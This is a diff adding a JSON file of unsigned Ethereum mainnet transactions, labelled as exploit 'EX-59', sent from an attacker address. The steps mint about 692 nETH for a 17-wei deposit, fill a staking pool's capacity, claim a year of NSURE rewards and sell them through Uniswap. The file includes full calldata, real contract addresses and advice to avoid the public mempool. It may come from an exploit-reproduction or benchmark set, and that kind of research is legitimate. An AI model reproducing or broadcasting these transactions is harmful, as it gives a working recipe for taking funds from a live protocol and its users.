@@ -1,0 +1,57 @@
+{
+  "chain_id": 1,
+  "pinned_block": 26682521,
+  "note": "Unsigned example txs for EX-59 setup at pinned state (remaining capacity 682.642290828713010419 nETH; 17 wei deposit). Re-read remaining/capacity live and regenerate calldata; do not broadcast from public mempool. Claim date ~1 year of blocks (2,628,000 blocks) from setup.",
+  "transactions": [
+    {
+      "step": 1,
+      "stage": "setup",
+      "from": "<ATTACKER_ADDRESS>",
+      "to": "0xa6b658Ce4b1CDb4E7d8f97dFFB549B8688CAFb84",
+      "value_wei": "17",
+      "data": "0xa3908e1b0000000000000000000000000000000000000000000000000000000000000011",
+      "estimated_gas": 118028,
+      "note": "convert(17) mints 692.032820924554048697 nETH (17 wei value included)"
+    },
+    {
+      "step": 2,
+      "stage": "setup",
+      "from": "<ATTACKER_ADDRESS>",
+      "to": "0xa6b658Ce4b1CDb4E7d8f97dFFB549B8688CAFb84",
+      "value_wei": "0",
+      "data": "0x095ea7b3000000000000000000000000b98ed9800fcd2982d26cf0e4a6b53c96bbeff6a600000000000000000000000000000000000000000000002501909ab7005624f3",
+      "estimated_gas": 70209,
+      "note": "approve CapitalStake for remaining capacity nETH"
+    },
+    {
+      "step": 3,
+      "stage": "setup",
+      "from": "<ATTACKER_ADDRESS>",
+      "to": "0xB98eD9800fCD2982d26Cf0E4a6B53C96bbeff6A6",
+      "value_wei": "0",
+      "data": "0xe2bbb158000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000002501909ab7005624f3",
+      "estimated_gas": 178646,
+      "note": "deposit(0, remaining) fills pool capacity to 100,000 nETH; user share 0.68264229%"
+    },
+    {
+      "step": 4,
+      "stage": "claim",
+      "from": "<ATTACKER_ADDRESS>",
+      "to": "0xB98eD9800fCD2982d26Cf0E4a6B53C96bbeff6A6",
+      "value_wei": "0",
+      "data": "0x379607f50000000000000000000000000000000000000000000000000000000000000000",
+      "estimated_gas": 147080,
+      "note": "claim(0) after reward accrual; 1-year warp yields 32,291.710925361440244861 NSURE"
+    },
+    {
+      "step": 5,
+      "stage": "sell",
+      "from": "<ATTACKER_ADDRESS>",
+      "to": "0x20945cA1df56D237fD40036d47E866C7DcCD2114",
+      "value_wei": "0",
+      "data": "0x095ea7b30000000000000000000000007a250d5630b4cf539739df2c5dacb4c659f2488d0000000000000000000000000000000000000000000006d689831dcc9922447d",
+      "estimated_gas": 70000,
+      "note": "approve Uniswap V2 router for NSURE; then swapExactTokensForETH on router 0x7a250d... (example amount = 1-year NSURE)"
+    }
+  ]
+}
